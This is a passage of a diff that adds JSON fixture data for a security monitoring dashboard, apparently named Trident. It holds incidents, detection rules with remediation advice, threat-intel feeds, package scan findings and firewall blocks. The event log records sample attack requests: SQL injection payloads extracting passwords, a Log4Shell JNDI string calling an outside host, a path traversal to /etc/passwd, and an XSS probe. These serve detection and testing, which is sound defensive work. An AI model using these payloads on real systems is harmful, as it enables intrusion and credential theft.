+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.201",
+     "status": "open",
+     "technique": "T1595.002",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T09:54:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 1,
+     "id": 1,
+     "opened_at": "2027-01-01T01:36:51.007481+00:00",
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.61",
+     "status": "open",
+     "technique": "T1595.002",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T01:36:51.007481+00:00"
+    }
+   ],
+   "next": null
+  },
+  "GET /incidents?status=resolved": {
+   "counts": {
+    "active": 9,
+    "resolved": 2
+   },
+   "incidents": [
+    {
+     "assignee": "theo",
+     "closed_at": "2027-01-01T08:06:51.007481+00:00",
+     "event_count": 1,
+     "id": 3,
+     "opened_at": "2027-01-01T07:48:51.007481+00:00",
+     "rule_id": "TRD-1002",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.88",
+     "status": "resolved",
+     "technique": "T1190",
+     "title": "Path traversal attempt",
+     "updated_at": "2027-01-01T08:06:51.007481+00:00"
+    },
+    {
+     "assignee": "anika",
+     "closed_at": "2027-01-01T05:00:51.007481+00:00",
+     "event_count": 1,
+     "id": 2,
+     "opened_at": "2027-01-01T04:06:51.007481+00:00",
+     "rule_id": "TRD-1004",
+     "severity": "critical",
+     "source": "http",
+     "src_ip": "198.51.100.200",
+     "status": "resolved",
+     "technique": "T1190",
+     "title": "Log4Shell attempt",
+     "updated_at": "2027-01-01T05:00:51.007481+00:00"
+    }
+   ],
+   "next": null
+  },
+  "GET /events": {
+   "events": [
+    {
+     "at": "2027-01-01T22:30:27.335630+00:00",
+     "detail": "GET /wp-login.php HTTP/1.1 curl/8.5.0",
+     "id": 50,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.137",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T22:15:58.145931+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "id": 49,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.169",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T21:54:58.509629+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "id": 48,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.163",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T21:47:13.287257+00:00",
+     "detail": "GET /.env HTTP/1.1 curl/8.5.0",
+     "id": 47,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.25",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T21:17:39.007481+00:00",
+     "detail": "sshd[2211]: Accepted password for backup from 203.0.113.140 port 50122",
+     "id": 46,
+     "incident_id": 11,
+     "rule_id": "TRD-2003",
+     "severity": "critical",
+     "source": "auth",
+     "src_ip": "203.0.113.140",
+     "technique": "T1078",
+     "title": "Signed in after password guessing"
+    },
+    {
+     "at": "2027-01-01T21:07:48.607481+00:00",
+     "detail": "5 failed sign-ins from one address within 2 minutes. The last one: sshd[2211]: Failed password for backup from 203.0.113.140 port 50122",
+     "id": 45,
+     "incident_id": 10,
+     "rule_id": "TRD-2001",
+     "severity": "high",
+     "source": "auth",
+     "src_ip": "203.0.113.140",
+     "technique": "T1110.001",
+     "title": "Password guessing"
+    },
+    {
+     "at": "2027-01-01T18:36:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+     "id": 44,
+     "incident_id": 9,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.17",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T17:11:36.923826+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "id": 43,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.142",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T16:43:17.366554+00:00",
+     "detail": "GET /.env HTTP/1.1 curl/8.5.0",
+     "id": 42,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.191",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T16:24:51.007481+00:00",
+     "detail": "20 connection attempts on different ports from one address within a minute. The last one: 203.0.113.9 opened a connection to 192.168.20.5 port 39",
+     "id": 41,
+     "incident_id": 8,
+     "rule_id": "TRD-3001",
+     "severity": "medium",
+     "source": "network",
+     "src_ip": "203.0.113.9",
+     "technique": "T1046",
+     "title": "Port scan"
+    },
+    {
+     "at": "2027-01-01T15:54:30.391081+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "id": 40,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.141",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T13:48:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%2010,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 39,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:48:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%2010,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 38,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:48:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%209,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 37,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:48:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%209,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 36,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:47:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%208,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 35,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:47:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%208,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 34,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:47:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%207,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 33,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:47:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%207,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 32,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:46:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%206,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 31,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:46:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%206,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 30,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:45:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%205,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 29,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:45:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%205,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 28,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:45:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%204,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 27,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:45:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%204,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 26,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:44:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%203,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 25,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:44:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%203,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 24,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:44:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%202,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 23,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:44:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%202,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 22,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:43:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%201,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 21,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:43:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%201,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 20,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%200,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 19,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%200,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 18,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T12:23:37.848618+00:00",
+     "detail": "GET /phpmyadmin/ HTTP/1.1 curl/8.5.0",
+     "id": 17,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.93",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T12:15:11.547363+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "id": 16,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.34",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T11:18:51.007481+00:00",
+     "detail": "GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1 Mozilla/5.0 (X11; Linux x86_64) Chrome/143.0.0.0",
+     "id": 15,
+     "incident_id": 5,
+     "rule_id": "TRD-1003",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.150",
+     "technique": "T1189",
+     "title": "Cross-site scripting attempt"
+    },
+    {
+     "at": "2027-01-01T10:49:56.104355+00:00",
+     "detail": "GET /phpmyadmin/ HTTP/1.1 curl/8.5.0",
+     "id": 14,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.125",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T10:06:59.325645+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "id": 13,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.33",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T09:54:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+     "id": 12,
+     "incident_id": 4,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.201",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T09:37:38.817796+00:00",
+     "detail": "GET /phpmyadmin/ HTTP/1.1 curl/8.5.0",
+     "id": 11,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.231",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T08:22:13.165660+00:00",
+     "detail": "GET /phpmyadmin/ HTTP/1.1 curl/8.5.0",
+     "id": 10,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.171",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T07:48:51.007481+00:00",
+     "detail": "GET /download?file=../../../../etc/passwd HTTP/1.1 Mozilla/5.0 (X11; Linux x86_64) Chrome/143.0.0.0",
+     "id": 9,
+     "incident_id": 3,
+     "rule_id": "TRD-1002",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.88",
+     "technique": "T1190",
+     "title": "Path traversal attempt"
+    },
+    {
+     "at": "2027-01-01T07:25:21.974591+00:00",
+     "detail": "GET /.env HTTP/1.1 curl/8.5.0",
+     "id": 8,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.127",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T05:28:16.753172+00:00",
+     "detail": "GET /phpmyadmin/ HTTP/1.1 curl/8.5.0",
+     "id": 7,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.177",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T04:50:10.643208+00:00",
+     "detail": "GET /.env HTTP/1.1 curl/8.5.0",
+     "id": 6,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.154",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T04:06:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 ${jndi:ldap://198.51.100.200:1389/a}",
+     "id": 5,
+     "incident_id": 2,
+     "rule_id": "TRD-1004",
+     "severity": "critical",
+     "source": "http",
+     "src_ip": "198.51.100.200",
+     "technique": "T1190",
+     "title": "Log4Shell attempt"
+    },
+    {
+     "at": "2027-01-01T03:57:49.253363+00:00",
+     "detail": "GET /.git/config HTTP/1.1 curl/8.5.0",
+     "id": 4,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.57",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T01:36:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+     "id": 3,
+     "incident_id": 1,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.61",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2026-12-31T23:49:38.212976+00:00",
+     "detail": "GET /.env HTTP/1.1 curl/8.5.0",
+     "id": 2,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.162",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2026-12-31T23:30:50.841570+00:00",
+     "detail": "GET /phpmyadmin/ HTTP/1.1 curl/8.5.0",
+     "id": 1,
+     "incident_id": null,
+     "rule_id": "TRD-1007",
+     "severity": "low",
+     "source": "http",
+     "src_ip": "192.0.2.151",
+     "technique": "T1595.003",
+     "title": "Search for exposed files"
+    }
+   ],
+   "next": null
+  },
+  "GET /rules": {
+   "log_files": [],
+   "rules": [
+    {
+     "advice": "Check whether the page that was requested builds SQL from user input, and switch it to parameterised queries.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-1001",
+     "name": "SQL injection attempt",
+     "severity": "high",
+     "sources": [
+      "http",
+      "log"
+     ],
+     "technique": "T1190"
+    },
+    {
+     "advice": "Make sure the application never opens a file path taken from a request.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-1002",
+     "name": "Path traversal attempt",
+     "severity": "high",
+     "sources": [
+      "http",
+      "log"
+     ],
+     "technique": "T1190"
+    },
+    {
+     "advice": "Escape everything users send before it is shown on a page, and add a Content-Security-Policy header.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-1003",
+     "name": "Cross-site scripting attempt",
+     "severity": "medium",
+     "sources": [
+      "http",
+      "log"
+     ],
+     "technique": "T1189"
+    },
+    {
+     "advice": "Find every Java service behind this address and confirm it runs Log4j 2.17.1 or newer.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-1004",
+     "name": "Log4Shell attempt",
+     "severity": "critical",
+     "sources": [
+      "http",
+      "log"
+     ],
+     "technique": "T1190"
+    },
+    {
+     "advice": "Make sure the application never passes request data to a shell.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-1005",
+     "name": "Command injection attempt",
+     "severity": "high",
+     "sources": [
+      "http",
+      "log"
+     ],
+     "technique": "T1059"
+    },
+    {
+     "advice": "If nobody on your team is testing this system, block the address.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-1006",
+     "name": "Attack tool detected",
+     "severity": "medium",
+     "sources": [
+      "http",
+      "log"
+     ],
+     "technique": "T1595.002"
+    },
+    {
+     "advice": "Confirm that none of these files can be downloaded from your server.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-1007",
+     "name": "Search for exposed files",
+     "severity": "low",
+     "sources": [
+      "http",
+      "log"
+     ],
+     "technique": "T1595.003"
+    },
+    {
+     "advice": "Turn on two-factor authentication for the accounts that were tried.",
+     "condition": "5 failed sign-ins from one address within 2 minutes",
+     "enabled": true,
+     "id": "TRD-2001",
+     "name": "Password guessing",
+     "severity": "high",
+     "sources": [
+      "auth",
+      "log"
+     ],
+     "technique": "T1110.001"
+    },
+    {
+     "advice": "One address is trying many accounts. Check all of them for weak or reused passwords.",
+     "condition": "5 failed sign-ins on different accounts from one address within 10 minutes",
+     "enabled": true,
+     "id": "TRD-2002",
+     "name": "Password spraying",
+     "severity": "high",
+     "sources": [
+      "auth",
+      "log"
+     ],
+     "technique": "T1110.003"
+    },
+    {
+     "advice": "Treat this account as taken over. Reset its password, sign it out everywhere and review what it did.",
+     "condition": "Within 30 minutes after TRD-2001",
+     "enabled": true,
+     "id": "TRD-2003",
+     "name": "Signed in after password guessing",
+     "severity": "critical",
+     "sources": [
+      "auth",
+      "log"
+     ],
+     "technique": "T1078"
+    },
+    {
+     "advice": "Close ports you don't need, and block the address if you don't know it.",
+     "condition": "20 connection attempts on different ports from one address within a minute",
+     "enabled": true,
+     "id": "TRD-3001",
+     "name": "Port scan",
+     "severity": "medium",
+     "sources": [
+      "network"
+     ],
+     "technique": "T1046"
+    },
+    {
+     "advice": "Limit the rate of new connections at your firewall or hosting provider.",
+     "condition": "500 connection attempts from one address within 10 seconds",
+     "enabled": true,
+     "id": "TRD-3002",
+     "name": "Connection flood",
+     "severity": "high",
+     "sources": [
+      "network"
+     ],
+     "technique": "T1498"
+    },
+    {
+     "advice": "Find the program that owns this connection and check whether it should be running.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-4001",
+     "name": "Contact with a known-bad address",
+     "severity": "high",
+     "sources": [
+      "host",
+      "network"
+     ],
+     "technique": "T1071"
+    },
+    {
+     "advice": "If you didn't start this service, find out what did. If you did, limit who can reach it.",
+     "condition": "",
+     "enabled": true,
+     "id": "TRD-4002",
+     "name": "New service open to the network",
+     "severity": "low",
+     "sources": [
+      "host"
+     ],
+     "technique": null
+    }
+   ]
+  },
+  "GET /traffic/model": {
+   "accuracy": 0.9982,
+   "classes": [
+    {
+     "label": "normal",
+     "precision": 1.0,
+     "recall": 0.9973,
+     "rows": 4494
+    },
+    {
+     "label": "port scan",
+     "precision": 1.0,
+     "recall": 0.9965,
+     "rows": 1125
+    },
+    {
+     "label": "password guessing",
+     "precision": 1.0,
+     "recall": 1.0,
+     "rows": 1125
+    },
+    {
+     "label": "flood",
+     "precision": 0.9965,
+     "recall": 1.0,
+     "rows": 1125
+    },
+    {
+     "label": "data exfiltration",
+     "precision": 0.9894,
+     "recall": 1.0,
+     "rows": 1125
+    }
+   ],
+   "importance": {
+    "average_packet": 0.1575,
+    "bytes_received": 0.0254,
+    "bytes_sent": 0.1412,
+    "connections": 0.081,
+    "hosts": 0.034,
+    "login_share": 0.2216,
+    "packets_per_second": 0.0516,
+    "ports": 0.0622,
+    "sent_share": 0.0477,
+    "unanswered_share": 0.1777
+   },
+   "origin": "generated traffic",
+   "rows": 8994,
+   "trained_at": "2027-01-01T23:00:54.066989+00:00"
+  },
+  "GET /intel": {
+   "connections": [
+    {
+     "address": "203.0.113.18",
+     "known_bad": false,
+     "port": 51522,
+     "program": "nginx"
+    },
+    {
+     "address": "203.0.113.57",
+     "known_bad": false,
+     "port": 40110,
+     "program": "nginx"
+    },
+    {
+     "address": "192.168.20.6",
+     "known_bad": false,
+     "port": 5432,
+     "program": "postgres"
+    },
+    {
+     "address": "192.168.20.14",
+     "known_bad": false,
+     "port": 52044,
+     "program": "sshd"
+    }
+   ],
+   "feeds": [
+    {
+     "credit": "Addresses on three or more public blocklists, updated daily. Public domain, by Miroslav Stampar.",
+     "enabled": true,
+     "error": null,
+     "indicators": 21533,
+     "key": "ipsum",
+     "name": "IPsum",
+     "refreshed_at": "2027-01-01T23:00:51.864624+00:00",
+     "url": "https://raw.githubusercontent.com/stamparm/ipsum/master/levels/3.txt"
+    },
+    {
+     "credit": "Networks run by spammers and criminals. Free to use, by The Spamhaus Project.",
+     "enabled": false,
+     "error": null,
+     "indicators": 0,
+     "key": "spamhaus-drop",
+     "name": "Spamhaus DROP",
+     "refreshed_at": null,
+     "url": "https://www.spamhaus.org/drop/drop_v4.json"
+    }
+   ],
+   "indicators": [
+    {
+     "created_at": "2027-01-01T23:00:51.279733+00:00",
+     "id": 2,
+     "kind": "network",
+     "note": "Sends us spam",
+     "value": "198.51.100.0/28"
+    },
+    {
+     "created_at": "2027-01-01T23:00:51.279124+00:00",
+     "id": 1,
+     "kind": "domain",
+     "note": "Phishing email of 28 December",
+     "value": "harbour-invoice.example"
+    }
+   ],
+   "limited": null
+  },
+  "GET /scans": {
+   "allowed": [
+    "this machine"
+   ],
+   "scans": [
+    {
+     "engine": "PyPI and npm advisories",
+     "error": null,
+     "findings": [
+      {
+       "detail": "2 known problems: CVE-2023-30861, CVE-2026-27205.",
+       "fix": "Update flask to 3.1.3 or newer.",
+       "id": 1,
+       "reference": "https://osv.dev/vulnerability/GHSA-m2qf-hxjv-5gpq",
+       "severity": "unrated",
+       "title": "flask 2.2.2"
+      },
+      {
+       "detail": "2 known problems: CVE-2024-1135, CVE-2024-6827.",
+       "fix": "Update gunicorn to 22.0.0 or newer.",
+       "id": 2,
+       "reference": "https://osv.dev/vulnerability/GHSA-w3h3-4rj7-4ph4",
+       "severity": "unrated",
+       "title": "gunicorn 20.1.0"
+      },
+      {
+       "detail": "5 known problems: CVE-2024-22195, CVE-2024-34064, CVE-2024-56326, CVE-2024-56201 and 1 more.",
+       "fix": "Update jinja2 to 3.1.6 or newer.",
+       "id": 3,
+       "reference": "https://osv.dev/vulnerability/GHSA-h5c8-rqwp-cp95",
+       "severity": "unrated",
+       "title": "jinja2 3.1.2"
+      },
+      {
+       "detail": "3 known problems: CVE-2024-35195, CVE-2024-47081, CVE-2026-25645.",
+       "fix": "Update requests to 2.33.0 or newer.",
+       "id": 4,
+       "reference": "https://osv.dev/vulnerability/GHSA-9wx4-h78v-vm56",
+       "severity": "unrated",
+       "title": "requests 2.31.0"
+      }
+     ],
+     "finished_at": "2027-01-01T23:00:52.406001+00:00",
+     "id": 1,
+     "kind": "packages",
+     "started_at": "2027-01-01T23:00:52.156451+00:00",
+     "started_by": "marina",
+     "status": "done",
+     "summary": "4 packages checked",
+     "target": "requirements.txt"
+    }
+   ]
+  },
+  "GET /firewall": {
+   "blocked": [
+    {
+     "address": "203.0.113.140",
+     "created_at": "2027-01-01T21:17:39.007481+00:00",
+     "created_by": "Trident",
+     "expires_at": "2027-01-02T23:00:51.007285+00:00",
+     "id": 4,
+     "incident_id": 11,
+     "reason": "Incident 11: Signed in after password guessing"
+    },
+    {
+     "address": "203.0.113.23",
+     "created_at": "2027-01-01T13:42:51.007481+00:00",
+     "created_by": "Trident",
+     "expires_at": "2027-01-01T23:40:51.007481+00:00",
+     "id": 3,
+     "incident_id": 6,
+     "reason": "Incident 6: SQL injection attempt"
+    },
+    {
+     "address": "203.0.113.88",
+     "created_at": "2027-01-01T07:48:51.007481+00:00",
+     "created_by": "Trident",
+     "expires_at": "2027-01-01T23:40:51.007481+00:00",
+     "id": 2,
+     "incident_id": 3,
+     "reason": "Incident 3: Path traversal attempt"
+    },
+    {
